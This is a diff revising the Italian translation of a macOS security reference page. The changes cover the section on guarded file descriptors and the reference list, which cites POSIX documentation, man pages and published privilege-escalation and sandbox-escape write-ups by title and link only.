 <details>
 
-<summary>Esempio di codice consumer</summary>
+<summary>Esempio di codice del consumatore</summary>
 
 ```c
 // gcc consumer.c -o consumer -lrt
@@ -441,24 +441,24 @@ int main() {
 
 </details>
 
-## Descrittori protetti di macOS
+## <span class="translation-source-anchor" id="macos-guarded-descriptors"></span>Descrittori protetti di macOS
 
-I **descrittori protetti di macOS** sono una funzionalità di sicurezza introdotta in macOS per migliorare la sicurezza e l'affidabilità delle **operazioni sui file descriptor** nelle applicazioni utente. Questi descrittori protetti consentono di associare specifiche restrizioni o «guard» ai file descriptor, applicate dal kernel.
+I **descrittori protetti di macOS** sono una funzionalità di sicurezza introdotta in macOS per migliorare la sicurezza e l'affidabilità delle **operazioni sui descrittori di file** nelle applicazioni utente. Questi descrittori protetti consentono di associare ai descrittori di file restrizioni specifiche, o «protezioni», applicate dal kernel.
 
-Questa funzionalità è particolarmente utile per prevenire alcune categorie di vulnerabilità, come l'**accesso non autorizzato ai file** o le **race condition**. Queste vulnerabilità si verificano, per esempio, quando un thread accede a un file descriptor, **consentendo a un altro thread vulnerabile di accedervi**, oppure quando un file descriptor viene **ereditato** da un processo figlio vulnerabile. Alcune funzioni relative a questa funzionalità sono:
+Questa funzionalità è particolarmente utile per prevenire alcune categorie di vulnerabilità di sicurezza, come l'**accesso non autorizzato ai file** o le **condizioni di competizione**. Queste vulnerabilità si verificano, per esempio, quando un thread che accede a una descrizione di file **consente a un altro thread vulnerabile di accedervi** , oppure quando un descrittore di file viene **ereditato** da un processo figlio vulnerabile. Alcune funzioni relative a questa funzionalità sono:
 
-- `guarded_open_np`: apre un file descriptor con una guard
+- `guarded_open_np`: apre un descrittore di file con una protezione
 - `guarded_close_np`: lo chiude
-- `change_fdguard_np`: modifica i flag della guard su un descriptor (può anche rimuovere la protezione)
+- `change_fdguard_np`: Modifica i flag di protezione su un descrittore (anche rimuovendo la protezione)
 
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
-- [1] [POSIX.1-2024 — Definizioni di base, cap. 4 (Autorizzazioni di accesso ai file, protezione delle directory, risoluzione dei nomi di percorso)](https://pubs.opengroup.org/onlinepubs/9799919799/basedefs/V1_chap04.html)
-- [2] [`chmod(1)` man page](https://keith.github.io/xcode-man-pages/chmod.1.html) (directory search/execute bit, ACL inheritance flags)
-- [3] [`open(2)` man page](https://keith.github.io/xcode-man-pages/open.2.html) (`O_NOFOLLOW`, `O_NOFOLLOW_ANY`, `O_RESOLVE_BENEATH`)
-- [4] [SektionEins - Escalation dei privilegi locali tramite DYLD_PRINT_TO_FILE in OS X 10.10](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html) (leaked FD without close-on-exec)
-- [5] [The Eclectic Light Company - Quali file system e servizi cloud preservano gli attributi estesi?](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)
-- [7] [Mickey (Jhftss) - Una nuova era di sandbox escape in macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [8] [Kandji - Alla scoperta delle vulnerabilità Apple: la storia dell'audit di diskarbitrationd e storagekitd, parte 1](https://www.kandji.io/blog/macos-audit-story-part1)
+- [1] [POSIX.1-2024 — Definizioni di base, cap. 4 (Permessi di accesso ai file, protezione delle directory, risoluzione dei percorsi)](https://pubs.opengroup.org/onlinepubs/9799919799/basedefs/V1_chap04.html)
+- [2] [Pagina man di `chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html) (bit di ricerca/esecuzione delle directory, flag di ereditarietà degli ACL)
+- [3] [Pagina man di `open(2)`](https://keith.github.io/xcode-man-pages/open.2.html) (`O_NOFOLLOW`, `O_NOFOLLOW_ANY`, `O_RESOLVE_BENEATH`)
+- [4] [SektionEins - Escalation dei privilegi locali tramite DYLD_PRINT_TO_FILE in OS X 10.10](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html) (descrittore di file trapelato senza close-on-exec)
+- [5] [The Eclectic Light Company - Quali file system e servizi cloud conservano gli attributi estesi?](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)
+- [7] [Mickey (Jhftss) - Una nuova era delle evasioni della sandbox di macOS](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [8] [Kandji - Alla scoperta delle vulnerabilità Apple: l'indagine su diskarbitrationd e storagekitd, parte 1](https://www.kandji.io/blog/macos-audit-story-part1)
 
 {{#include ../../../../banners/hacktricks-training.md}}
